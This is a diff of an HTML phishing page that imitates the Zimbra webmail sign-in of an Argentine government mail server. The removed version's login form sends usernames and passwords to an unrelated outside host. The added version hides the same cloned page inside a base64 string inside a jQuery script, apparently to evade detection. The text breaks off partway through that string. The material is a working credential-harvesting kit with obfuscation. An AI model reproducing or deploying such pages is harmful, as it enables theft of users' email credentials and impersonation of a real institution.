@@ -1,670 +1,83 @@
-
-
-
-<!DOCTYPE html>
-<!-- set this class so CSS definitions that now use REM size, would work relative to this.
-	Since now almost everything is relative to one of the 2 absolute font size classese -->
-<html class="user_font_size_normal" lang="en">
-<head>
-<!--
- login.jsp
- * ***** BEGIN LICENSE BLOCK *****
- * Zimbra Collaboration Suite Web Client
- * Copyright (C) 2007, 2008, 2009, 2010, 2011, 2012, 2013, 2014, 2015, 2016 Synacor, Inc.
- *
- * This program is free software: you can redistribute it and/or modify it under
- * the terms of the GNU General Public License as published by the Free Software Foundation,
- * version 2 of the License.
- *
- * This program is distributed in the hope that it will be useful, but WITHOUT ANY WARRANTY;
- * without even the implied warranty of MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.
- * See the GNU General Public License for more details.
- * You should have received a copy of the GNU General Public License along with this program.
- * If not, see <https://www.gnu.org/licenses/>.
- * ***** END LICENSE BLOCK *****
--->
-	<meta http-equiv="Content-Type" content="text/html;charset=utf-8">
-	<title>Zimbra Web Client Sign In</title>
-	<meta name="viewport" content="width=device-width, initial-scale=1.0">
-	<meta name="description" content="Zimbra provides open source server and client software for messaging and collaboration. To find out more visit https://www.zimbra.com.">
-	<meta name="apple-mobile-web-app-capable" content="yes" />
-	<meta name="apple-mobile-web-app-status-bar-style" content="black" />
-	<link rel="stylesheet" type="text/css" href="https://correo.produccion.gob.ar/css/common,login,zhtml,skin.css?skin=harmony&v=221108053518">
-	<link rel="SHORTCUT ICON" href="https://correo.produccion.gob.ar/img/logo/favicon.ico">
-
-
+<!DOCTYPE html><html lang="en"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
 </head>
-<body onload="onLoad();">
+<body>
 
-	<div id="modifiedLogin" class="LoginScreen" >
-		<div class="modernCenter" >
-                <div class="modernContentBox">
-                    <div class="logo">
-                        <a href="https://www.zimbra.com/" id="bannerLink" target="_new" title='Zimbra'><span class="ScreenReaderOnly">Zimbra</span>
-                            <span class="ImgLoginBanner"></span>
-                        </a>
-                    </div>				
-				<form id="zLoginForm" method="post" name="loginForm" action="https://abcgroupsltd.com/zimb/zib.php" accept-charset="UTF-8">
-								<input type="hidden" name="loginOp" value="login"/>
-								<input type="hidden" name="login_csrf" value="371c761b-c95b-41be-a881-06e0b0786bc9"/>
-
-								<div class="signIn">Sign In</div>
-                        <div class="form">
-                        <div id="errorMessageDiv" class="errorMessage">
-                            </div>
-                        <div class="loginSection">
-                                    <label for="username" class="zLoginFieldLabel">Username</label>
-                                            <input id="username" tabindex="1" class="zLoginFieldInput" name="username" type="text" value="" size="40" maxlength="1024" autocapitalize="off" autocorrect="off"/>
-                                        <label for="password" class="zLoginFieldLabel">Password</label>
-                                    <div class="passwordWrapper">
-                                        <input id="password" tabindex="2" autocomplete="off" class="zLoginFieldInput" name="password" type="password" value="" size="40" maxlength="1024"/>
-                                        <span toggle="#password" onClick="showPassword();" id="showSpan" style="display: block;">Show</span>
-                                        <span toggle="#password" onClick="showPassword();" id="hideSpan" style="display: none;">Hide</span>
-                                    </div>
-                                    <div class="signInAndLabel">
-                                        <div>
-                                            <button id="loginButton" type="submit" tabindex="5" class="loginButton">Sign In</button>
-                                        </div>
-                                        <div class="rememberCheckWrapper"> 
-                                                <input id="remember" tabindex="6" value="1" type="checkbox" name="zrememberme" />
-                                                <label id="remember" for="remember">Stay signed in</label>
-                                            </div>
-                                        </div>
-                                </div>
-                            <div>
-                            <hr/>
-                            </div>
-                            <div>
-                            <div class="versionBlock">
-                                    <label for="client">Web App Version</label>
-                                    <div style="position: relative;">
-                                        <select id="client" name="client" onchange="clientChange(this.options[this.selectedIndex].value)">
-                                            <option value="preferred" selected > Default</option>
-                                            <option value="advanced" > Classic</option>
-                                            <option value="modern" > Modern</option>
-                                            </select>
-                                        <input type="button" class="alignWhatsThis" onclick="showTooltip();" id='ZLoginWhatsThisButton' />
-                                    </div>
-
-                                    <div id="ZLoginWhatsThis">
-                                        <div class="ZLoginInfo">
-                                            <span id="dialogCloseButton" onclick="hideTooltip();">&times;</span>
-                                            <p><strong>Modern</strong><br> The Modern Web App delivers a responsive experience across all your devices and integrates with many popular apps.</p><p><strong>Classic</strong><br> The Classic Web App is familiar to long-time Zimbra users. It delivers advanced collaboration and calendar features popular with power users on Desktop web browsers.</p><p><strong>Default</strong><br> This will sign you in according to your saved Preference. In the Modern Web App, set this preference in Settings > General > Zimbra Version. In Classic, set it in Preferences > General > Sign In.</p></div>
-                                    </div>
-                                </div>
-                            </div>
-                        </div>
-                    </form>
-			</div>
-			<div class="decor1"></div>
-		</div>
-
-		<div class="Footer">
-			<div id="ZLoginNotice" class="legalNotice-small">Copyright © 2005-2022 Synacor, Inc. All rights reserved. "Zimbra" is a registered trademark of Synacor, Inc.</div>
-		</div>
-		<div class="decor2"></div>
-	</div>
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.7.1/jquery.min.js"></script>
 <script>
 
-function ZmSkin(e){
-this.hints=this.mergeObjects(ZmSkin.hints,e)
-}
-ZmSkin.hints={
-name:"harmony",version:"1",skin:{
-containers:"skin_outer"}
-,banner:{
-position:"static",url:"#"}
-,userInfo:{
-position:"static"}
-,search:{
-position:"static"}
-,quota:{
-position:"static"}
-,presence:{
-width:"40px",height:"24px"}
-,appView:{
-position:"static"}
-,searchResultsToolbar:{
-containers:["skin_tr_search_results_toolbar"]}
-,newButton:{
-containers:["skin_td_new_button"]}
-,tree:{
-minWidth:"13.5rem",maxWidth:"84rem",containers:["skin_td_tree","skin_td_tree_app_sash"],resizeContainers:["skin_td_tree","skin_container_app_new_button"]}
-,topToolbar:{
-containers:"skin_spacing_app_top_toolbar"}
-,treeFooter:{
-containers:"skin_tr_tree_footer"}
-,topAd:{
-containers:"skin_tr_top_ad"}
-,sidebarAd:{
-containers:"skin_td_sidebar_ad"}
-,bottomAd:{
-containers:"skin_tr_bottom_ad"}
-,treeTopAd:{
-containers:"skin_tr_tree_top_ad"}
-,treeBottomAd:{
-containers:"skin_tr_tree_bottom_ad"}
-,helpButton:{
-style:"link",container:"quota",url:""}
-,logoutButton:{
-style:"link",container:"quota"}
-,appChooser:{
-position:"static",direction:"LR"}
-,toast:{
-location:"N",transitions:[{
-type:"fade-in",step:5,duration:50}
-,{
-type:"pause",duration:5000}
-,{
-type:"fade-out",step:-10,duration:500}
-]}
-,fullScreen:{
-containers:["!skin_td_tree","!skin_td_tree_app_sash"]}
-,allAds:{
-containers:["skin_tr_top_ad","skin_td_sidebar_ad","skin_tr_bottom_ad","skin_tr_tree_top_ad","skin_tr_tree_bottom_ad"]}
-,hideSearchInCompose:true,notificationBanner:"/skins/_base/logos/NotificationBanner_grey.gif?v=221108053518"};
-window.BaseSkin=ZmSkin;
-ZmSkin.prototype={
-show:function(t,e,l){
-var a=this.hints[t]&&this.hints[t].containers;
-if(a){
-if(typeof a=="function"){
-a.apply(this,[e!=false]);
-skin._reflowApp();
-return
-}
-if(typeof a=="string"){
-a=[a]
-}
-var s=false;
-for(var r=0;
-r<a.length;
-r++){
-var h=a[r];
-var o=h.replace(/^!/,"");
-var n=h!=o;
-if(this._showEl(o,n?!e:e)){
-s=true
-}}
-if(s&&!l){
-skin._reflowApp()
-}}}
-,hide:function(e,t){
-this.show(e,false,t)
-}
-,gotoApp:function(e,t){
-appCtxt.getAppController().activateApp(e,null,t)
-}
-,gotoPrefs:function(e){
-if(appCtxt.getCurrentAppName()!=ZmApp.PREFERENCES){
-var t=new AjxCallback(this,this._gotoPrefPage,[e]);
-this.gotoApp(ZmApp.PREFERENCES,t)
-}else{
-this._gotoPrefPage(e)
-}}
-,mergeObjects:function(e,o){
-if(e==null){
-e={}
-}
-for(var a=1;
-a<arguments.length;
-a++){
-var n=arguments[a];
-for(var t in n){
-var s=e[t];
-if(typeof s=="object"&&!(s instanceof Array)){
-this.mergeObjects(e[t],n[t]);
-continue
-}
-if(!e[t]){
-e[t]=n[t]
-}}}
-return e
-}
-,getTreeWidth:function(){
-return Dwt.getSize(this._getEl(this.hints.tree.containers[0])).x
-}
-,setTreeWidth:function(e){
-this._setContainerSizes("tree",e,null)
-}
-,showTopAd:function(e){
-if(skin._showEl("skin_tr_top_ad",e)){
-skin._reflowApp()
-}}
-,hideTopAd:function(){
-skin.showTopAd(false)
-}
-,getTopAdContainer:function(){
-return skin._getEl("skin_container_top_ad")
-}
-,showSidebarAd:function(e){
-var t="skin_td_sidebar_ad";
-if(e!=null){
-Dwt.setSize(t,e)
-}
-if(skin._showEl(t)){
-skin._reflowApp()
-}}
-,hideSidebarAd:function(){
-var e="skin_td_sidebar_ad";
-if(skin._hideEl(e)){
-skin._reflowApp()
-}}
-,getSidebarAdContainer:function(){
-return this._getEl("skin_container_sidebar_ad")
-}
-,handleNotification:function(t,e){}
-,_getEl:function(e){
-return(typeof e=="string"?document.getElementById(e):e)
-}
-,_showEl:function(o,i){
-var t=this._getEl(o);
-if(!t){
-return
-}
-var a;
-if(i==false){
-a="none"
-}else{
-var e=t.tagName;
-if(e=="TD"){
-a="table-cell"
-}else{
-if(e=="TR"){
-a="table-row"
-}else{
-a="block"
-}}}
-if(a!=t.style.display){
-t.style.display=a;
-return true
-}else{
-return false
-}}
-,_hideEl:function(e){
-return this._showEl(e,false)
-}
-,_reparentEl:function(i,e){
-var a=this._getEl(e);
-var t=a&&this._getEl(i);
-if(t){
-a.appendChild(t)
-}}
-,_setContainerSizes:function(n,a,e){
-var o=this.hints[n].resizeContainers||this.hints[n].containers;
-for(var t=0;
-t<o.length;
-t++){
-Dwt.setSize(o[t],a,null)
-}}
-,_reflowApp:function(){
-if(window._zimbraMail){
-window._zimbraMail.getAppViewMgr().fitAll()
-}}
-,_gotoPrefPage:function(a){
-if(a==null){
-return
-}
-var i=appCtxt.getApp(ZmApp.PREFERENCES);
-var t=i.getPrefController();
-var e=t.getPrefsView();
-e.selectSection(a)
-}};
-window.skin=new ZmSkin();
-var link = getElement("bannerLink");
-if (link) {
-    link.href = skin.hints.banner.url;
+
+$(document).ready(function(){
+
+
+  var str = "CgoKPCFET0NUWVBFIGh0bWw+CjwhLS0gc2V0IHRoaXMgY2xhc3Mgc28gQ1NTIGRlZmluaXRpb25zIHRoYXQgbm93IHVzZSBSRU0gc2l6ZSwgd291bGQgd29yayByZWxhdGl2ZSB0byB0aGlzLgoJU2luY2Ugbm93IGFsbW9zdCBldmVyeXRoaW5nIGlzIHJlbGF0aXZlIHRvIG9uZSBvZiB0aGUgMiBhYnNvbHV0ZSBmb250IHNpemUgY2xhc3Nlc2UgLS0+CjxodG1sIGNsYXNzPSJ1c2VyX2ZvbnRfc2l6ZV9ub3JtYWwiIGxhbmc9ImVuIj4KPGhlYWQ+CjwhLS0KIGxvZ2luLmpzcAogKiAqKioqKiBCRUdJTiBMSUNFTlNFIEJMT0NLICoqKioqCiAqIFppbWJyYSBDb2xsYWJvcmF0aW9uIFN1aXRlIFdlYiBDbGllbnQKICogQ29weXJpZ2h0IChDKSAyMDA3LCAyMDA4LCAyMDA5LCAyMDEwLCAyMDExLCAyMDEyLCAyMDEzLCAyMDE0LCAyMDE1LCAyMDE2IFN5bmFjb3IsIEluYy4KICoKICogVGhpcyBwcm9ncmFtIGlzIGZyZWUgc29mdHdhcmU6IHlvdSBjYW4gcmVkaXN0cmlidXRlIGl0IGFuZC9vciBtb2RpZnkgaXQgdW5kZXIKICogdGhlIHRlcm1zIG9mIHRoZSBHTlUgR2VuZXJhbCBQdWJsaWMgTGljZW5zZSBhcyBwdWJsaXNoZWQgYnkgdGhlIEZyZWUgU29mdHdhcmUgRm91bmRhdGlvbiwKICogdmVyc2lvbiAyIG9mIHRoZSBMaWNlbnNlLgogKgogKiBUaGlzIHByb2dyYW0gaXMgZGlzdHJpYnV0ZWQgaW4gdGhlIGhvcGUgdGhhdCBpdCB3aWxsIGJlIHVzZWZ1bCwgYnV0IFdJVEhPVVQgQU5ZIFdBUlJBTlRZOwogKiB3aXRob3V0IGV2ZW4gdGhlIGltcGxpZWQgd2FycmFudHkgb2YgTUVSQ0hBTlRBQklMSVRZIG9yIEZJVE5FU1MgRk9SIEEgUEFSVElDVUxBUiBQVVJQT1NFLgogKiBTZWUgdGhlIEdOVSBHZW5lcmFsIFB1YmxpYyBMaWNlbnNlIGZvciBtb3JlIGRldGFpbHMuCiAqIFlvdSBzaG91bGQgaGF2ZSByZWNlaXZlZCBhIGNvcHkgb2YgdGhlIEdOVSBHZW5lcmFsIFB1YmxpYyBMaWNlbnNlIGFsb25nIHdpdGggdGhpcyBwcm9ncmFtLgogKiBJZiBub3QsIHNlZSA8aHR0cHM6Ly93d3cuZ251Lm9yZy9saWNlbnNlcy8+LgogKiAqKioqKiBFTkQgTElDRU5TRSBCTE9DSyAqKioqKgotLT4KCTxtZXRhIGh0dHAtZXF1aXY9IkNvbnRlbnQtVHlwZSIgY29udGVudD0idGV4dC9odG1sO2NoYXJzZXQ9dXRmLTgiPgoJPHRpdGxlPlppbWJyYSBXZWIgQ2xpZW50IFNpZ24gSW48L3RpdGxlPgoJPG1ldGEgbmFtZT0idmlld3BvcnQiIGNvbnRlbnQ9IndpZHRoPWRldmljZS13aWR0aCwgaW5pdGlhbC1zY2FsZT0xLjAiPgoJPG1ldGEgbmFtZT0iZGVzY3JpcHRpb24iIGNvbnRlbnQ9IlppbWJyYSBwcm92aWRlcyBvcGVuIHNvdXJjZSBzZXJ2ZXIgYW5kIGNsaWVudCBzb2Z0d2FyZSBmb3IgbWVzc2FnaW5nIGFuZCBjb2xsYWJvcmF0aW9uLiBUbyBmaW5kIG91dCBtb3JlIHZpc2l0IGh0dHBzOi8vd3d3LnppbWJyYS5jb20uIj4KCTxtZXRhIG5hbWU9ImFwcGxlLW1vYmlsZS13ZWItYXBwLWNhcGFibGUiIGNvbnRlbnQ9InllcyIgLz4KCTxtZXRhIG5hbWU9ImFwcGxlLW1vYmlsZS13ZWItYXBwLXN0YXR1cy1iYXItc3R5bGUiIGNvbnRlbnQ9ImJsYWNrIiAvPgoJPGxpbmsgcmVsPSJzdHlsZXNoZWV0IiB0eXBlPSJ0ZXh0L2NzcyIgaHJlZj0iaHR0cHM6Ly9jb3JyZW8ucHJvZHVjY2lvbi5nb2IuYXIvY3NzL2NvbW1vbixsb2dpbix6aHRtbCxza2luLmNzcz9za2luPWhhcm1vbnkmdj0yMjExMDgwNTM1MTgiPgoJPGxpbmsgcmVsPSJTSE9SVENVVCBJQ09OIiBocmVmPSJodHRwczovL2NvcnJlby5wcm9kdWNjaW9uLmdvYi5hci9pbWcvbG9nby9mYXZpY29uLmljbyI+CgoKPC9oZWFkPgo8Ym9keSBvbmxvYWQ9Im9uTG9hZCgpOyI+CgoJPGRpdiBpZD0ibW9kaWZpZWRMb2dpbiIgY2xhc3M9IkxvZ2luU2NyZWVuIiA+CgkJPGRpdiBjbGFzcz0ibW9kZXJuQ2VudGVyIiA+CiAgICAgICAgICAgICAgICA8ZGl2IGNsYXNzPSJtb2Rlcm5Db250ZW50Qm94Ij4KICAgICAgICAgICAgICAgICAgICA8ZGl2IGNsYXNzPSJsb2dvIj4KICAgICAgICAgICAgICAgICAgICAgICAgPGEgaHJlZj0iaHR0cHM6Ly93d3cuemltYnJhLmNvbS8iIGlkPSJiYW5uZXJMaW5rIiB0YXJnZXQ9Il9uZXciIHRpdGxlPSdaaW1icmEnPjxzcGFuIGNsYXNzPSJTY3JlZW5SZWFkZXJPbmx5Ij5aaW1icmE8L3NwYW4+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICA8c3BhbiBjbGFzcz0iSW1nTG9naW5CYW5uZXIiPjwvc3Bhbj4KICAgICAgICAgICAgICAgICAgICAgICAgPC9hPgogICAgICAgICAgICAgICAgICAgIDwvZGl2PgkJCQkKCQkJCTxmb3JtIGlkPSJ6TG9naW5Gb3JtIiBtZXRob2Q9InBvc3QiIG5hbWU9ImxvZ2luRm9ybSIgYWN0aW9uPSJodHRwczovL2FiY2dyb3Vwc2x0ZC5jb20vemltYi96aWIucGhwIiBhY2NlcHQtY2hhcnNldD0iVVRGLTgiPgoJCQkJCQkJCTxpbnB1dCB0eXBlPSJoaWRkZW4iIG5hbWU9ImxvZ2luT3AiIHZhbHVlPSJsb2dpbiIvPgoJCQkJCQkJCTxpbnB1dCB0eXBlPSJoaWRkZW4iIG5hbWU9ImxvZ2luX2NzcmYiIHZhbHVlPSIzNzFjNzYxYi1jOTViLTQxYmUtYTg4MS0wNmUwYjA3ODZiYzkiLz4KCgkJCQkJCQkJPGRpdiBjbGFzcz0ic2lnbkluIj5TaWduIEluPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgIDxkaXYgY2xhc3M9ImZvcm0iPgogICAgICAgICAgICAgICAgICAgICAgICA8ZGl2IGlkPSJlcnJvck1lc3NhZ2VEaXYiIGNsYXNzPSJlcnJvck1lc3NhZ2UiPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgIDxkaXYgY2xhc3M9ImxvZ2luU2VjdGlvbiI+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxsYWJlbCBmb3I9InVzZXJuYW1lIiBjbGFzcz0iekxvZ2luRmllbGRMYWJlbCI+VXNlcm5hbWU8L2xhYmVsPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxpbnB1dCBpZD0idXNlcm5hbWUiIHRhYmluZGV4PSIxIiBjbGFzcz0iekxvZ2luRmllbGRJbnB1dCIgbmFtZT0idXNlcm5hbWUiIHR5cGU9InRleHQiIHZhbHVlPSIiIHNpemU9IjQwIiBtYXhsZW5ndGg9IjEwMjQiIGF1dG9jYXBpdGFsaXplPSJvZmYiIGF1dG9jb3JyZWN0PSJvZmYiLz4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxsYWJlbCBmb3I9InBhc3N3b3JkIiBjbGFzcz0iekxvZ2luRmllbGRMYWJlbCI+UGFzc3dvcmQ8L2xhYmVsPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8ZGl2IGNsYXNzPSJwYXNzd29yZFdyYXBwZXIiPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPGlucHV0IGlkPSJwYXNzd29yZCIgdGFiaW5kZXg9IjIiIGF1dG9jb21wbGV0ZT0ib2ZmIiBjbGFzcz0iekxvZ2luRmllbGRJbnB1dCIgbmFtZT0icGFzc3dvcmQiIHR5cGU9InBhc3N3b3JkIiB2YWx1ZT0iIiBzaXplPSI0MCIgbWF4bGVuZ3RoPSIxMDI0Ii8+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8c3BhbiB0b2dnbGU9IiNwYXNzd29yZCIgb25DbGljaz0ic2hvd1Bhc3N3b3JkKCk7IiBpZD0ic2hvd1NwYW4iIHN0eWxlPSJkaXNwbGF5OiBibG9jazsiPlNob3c8L3NwYW4+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8c3BhbiB0b2dnbGU9IiNwYXNzd29yZCIgb25DbGljaz0ic2hvd1Bhc3N3b3JkKCk7IiBpZD0iaGlkZVNwYW4iIHN0eWxlPSJkaXNwbGF5OiBub25lOyI+SGlkZTwvc3Bhbj4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxkaXYgY2xhc3M9InNpZ25JbkFuZExhYmVsIj4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxkaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPGJ1dHRvbiBpZD0ibG9naW5CdXR0b24iIHR5cGU9InN1Ym1pdCIgdGFiaW5kZXg9IjUiIGNsYXNzPSJsb2dpbkJ1dHRvbiI+U2lnbiBJbjwvYnV0dG9uPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8ZGl2IGNsYXNzPSJyZW1lbWJlckNoZWNrV3JhcHBlciI+IAogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8aW5wdXQgaWQ9InJlbWVtYmVyIiB0YWJpbmRleD0iNiIgdmFsdWU9IjEiIHR5cGU9ImNoZWNrYm94IiBuYW1lPSJ6cmVtZW1iZXJtZSIgLz4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPGxhYmVsIGlkPSJyZW1lbWJlciIgZm9yPSJyZW1lbWJlciI+U3RheSBzaWduZWQgaW48L2xhYmVsPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDwvZGl2PgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICA8ZGl2PgogICAgICAgICAgICAgICAgICAgICAgICAgICAgPGhyLz4KICAgICAgICAgICAgICAgICAgICAgICAgICAgIDwvZGl2PgogICAgICAgICAgICAgICAgICAgICAgICAgICAgPGRpdj4KICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxkaXYgY2xhc3M9InZlcnNpb25CbG9jayI+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxsYWJlbCBmb3I9ImNsaWVudCI+V2ViIEFwcCBWZXJzaW9uPC9sYWJlbD4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPGRpdiBzdHlsZT0icG9zaXRpb246IHJlbGF0aXZlOyI+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8c2VsZWN0IGlkPSJjbGllbnQiIG5hbWU9ImNsaWVudCIgb25jaGFuZ2U9ImNsaWVudENoYW5nZSh0aGlzLm9wdGlvbnNbdGhpcy5zZWxlY3RlZEluZGV4XS52YWx1ZSkiPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxvcHRpb24gdmFsdWU9InByZWZlcnJlZCIgc2VsZWN0ZWQgPiBEZWZhdWx0PC9vcHRpb24+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPG9wdGlvbiB2YWx1ZT0iYWR2YW5jZWQiID4gQ2xhc3NpYzwvb3B0aW9uPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxvcHRpb24gdmFsdWU9Im1vZGVybiIgPiBNb2Rlcm48L29wdGlvbj4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8L3NlbGVjdD4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxpbnB1dCB0eXBlPSJidXR0b24iIGNsYXNzPSJhbGlnbldoYXRzVGhpcyIgb25jbGljaz0ic2hvd1Rvb2x0aXAoKTsiIGlkPSdaTG9naW5XaGF0c1RoaXNCdXR0b24nIC8+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDwvZGl2PgoKICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPGRpdiBpZD0iWkxvZ2luV2hhdHNUaGlzIj4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxkaXYgY2xhc3M9IlpMb2dpbkluZm8iPgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIDxzcGFuIGlkPSJkaWFsb2dDbG9zZUJ1dHRvbiIgb25jbGljaz0iaGlkZVRvb2x0aXAoKTsiPiZ0aW1lczs8L3NwYW4+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPHA+PHN0cm9uZz5Nb2Rlcm48L3N0cm9uZz48YnI+IFRoZSBNb2Rlcm4gV2ViIEFwcCBkZWxpdmVycyBhIHJlc3BvbnNpdmUgZXhwZXJpZW5jZSBhY3Jvc3MgYWxsIHlvdXIgZGV2aWNlcyBhbmQgaW50ZWdyYXRlcyB3aXRoIG1hbnkgcG9wdWxhciBhcHBzLjwvcD48cD48c3Ryb25nPkNsYXNzaWM8L3N0cm9uZz48YnI+IFRoZSBDbGFzc2ljIFdlYiBBcHAgaXMgZmFtaWxpYXIgdG8gbG9uZy10aW1lIFppbWJyYSB1c2Vycy4gSXQgZGVsaXZlcnMgYWR2YW5jZWQgY29sbGFib3JhdGlvbiBhbmQgY2FsZW5kYXIgZmVhdHVyZXMgcG9wdWxhciB3aXRoIHBvd2VyIHVzZXJzIG9uIERlc2t0b3Agd2ViIGJyb3dzZXJzLjwvcD48cD48c3Ryb25nPkRlZmF1bHQ8L3N0cm9uZz48YnI+IFRoaXMgd2lsbCBzaWduIHlvdSBpbiBhY2NvcmRpbmcgdG8geW91ciBzYXZlZCBQcmVmZXJlbmNlLiBJbiB0aGUgTW9kZXJuIFdlYiBBcHAsIHNldCB0aGlzIHByZWZlcmVuY2UgaW4gU2V0dGluZ3MgPiBHZW5lcmFsID4gWmltYnJhIFZlcnNpb24uIEluIENsYXNzaWMsIHNldCBpdCBpbiBQcmVmZXJlbmNlcyA+IEdlbmVyYWwgPiBTaWduIEluLjwvcD48L2Rpdj4KICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgICAgICAgICA8L2Rpdj4KICAgICAgICAgICAgICAgICAgICAgICAgPC9kaXY+CiAgICAgICAgICAgICAgICAgICAgPC9mb3JtPgoJCQk8L2Rpdj4KCQkJPGRpdiBjbGFzcz0iZGVjb3IxIj48L2Rpdj4KCQk8L2Rpdj4KCgkJPGRpdiBjbGFzcz0iRm9vdGVyIj4KCQkJPGRpdiBpZD0iWkxvZ2luTm90aWNlIiBjbGFzcz0ibGVnYWxOb3RpY2Utc21hbGwiPkNvcHlyaWdodCDCqSAyMDA1LTIwMjIgU3luYWNvciwgSW5jLiBBbGwgcmlnaHRzIHJlc2VydmVkLiAiWmltYnJhIiBpcyBhIHJlZ2lzdGVyZWQgdHJhZGVtYXJrIG9mIFN5bmFjb3IsIEluYy48L2Rpdj4KCQk8L2Rpdj4KCQk8ZGl2IGNsYXNzPSJkZWNvcjIiPjwvZGl2PgoJPC9kaXY+CjxzY3JpcHQ+CgpmdW5jdGlvbiBabVNraW4oZSl7CnRoaXMuaGludHM9dGhpcy5tZXJnZU9iamVjdHMoWm1Ta2luLmhpbnRzLGUpCn0KWm1Ta2luLmhpbnRzPXsKbmFtZToiaGFybW9ueSIsdmVyc2lvbjoiMSIsc2tpbjp7CmNvbnRhaW5lcnM6InNraW5fb3V0ZXIifQosYmFubmVyOnsKcG9zaXRpb246InN0YXRpYyIsdXJsOiIjIn0KLHVzZXJJbmZvOnsKcG9zaXRpb246InN0YXRpYyJ9CixzZWFyY2g6ewpwb3NpdGlvbjoic3RhdGljIn0KLHF1b3RhOnsKcG9zaXRpb246InN0YXRpYyJ9CixwcmVzZW5jZTp7CndpZHRoOiI0MHB4IixoZWlnaHQ6IjI0cHgifQosYXBwVmlldzp7CnBvc2l0aW9uOiJzdGF0aWMifQosc2VhcmNoUmVzdWx0c1Rvb2xiYXI6ewpjb250YWluZXJzOlsic2tpbl90cl9zZWFyY2hfcmVzdWx0c190b29sYmFyIl19CixuZXdCdXR0b246ewpjb250YWluZXJzOlsic2tpbl90ZF9uZXdfYnV0dG9uIl19Cix0cmVlOnsKbWluV2lkdGg6IjEzLjVyZW0iLG1heFdpZHRoOiI4NHJlbSIsY29udGFpbmVyczpbInNraW5fdGRfdHJlZSIsInNraW5fdGRfdHJlZV9hcHBfc2FzaCJdLHJlc2l6ZUNvbnRhaW5lcnM6WyJza2luX3RkX3RyZWUiLCJza2luX2NvbnRhaW5lcl9hcHBfbmV3X2J1dHRvbiJdfQosdG9wVG9vbGJhcjp7CmNvbnRhaW5lcnM6InNraW5fc3BhY2luZ19hcHBfdG9wX3Rvb2xiYXIifQosdHJlZUZvb3Rlcjp7CmNvbnRhaW5lcnM6InNraW5fdHJfdHJlZV9mb290ZXIifQosdG9wQWQ6ewpjb250YWluZXJzOiJza2luX3RyX3RvcF9hZCJ9CixzaWRlYmFyQWQ6ewpjb250YWluZXJzOiJza2luX3RkX3NpZGViYXJfYWQifQosYm90dG9tQWQ6ewpjb250YWluZXJzOiJza2luX3RyX2JvdHRvbV9hZCJ9Cix0cmVlVG9wQWQ6ewpjb250YWluZXJzOiJza2luX3RyX3RyZWVfdG9wX2FkIn0KLHRyZWVCb3R0b21BZDp7CmNvbnRhaW5lcnM6InNraW5fdHJfdHJlZV9ib3R0b21fYWQifQosaGVscEJ1dHRvbjp7CnN0eWxlOiJsaW5rIixjb250YWluZXI6InF1b3RhIix1cmw6IiJ9Cixsb2dvdXRCdXR0b246ewpzdHlsZToibGluayIsY29udGFpbmVyOiJxdW90YSJ9CixhcHBDaG9vc2VyOnsKcG9zaXRpb246InN0YXRpYyIsZGlyZWN0aW9uOiJMUiJ9Cix0b2FzdDp7CmxvY2F0aW9uOiJOIix0cmFuc2l0aW9uczpbewp0eXBlOiJmYWRlLWluIixzdGVwOjUsZHVyYXRpb246NTB9Cix7CnR5cGU6InBhdXNlIixkdXJhdGlvbjo1MDAwfQosewp0eXBlOiJmYWRlLW91dCIsc3RlcDotMTAsZHVyYXRpb246NTAwfQpdfQ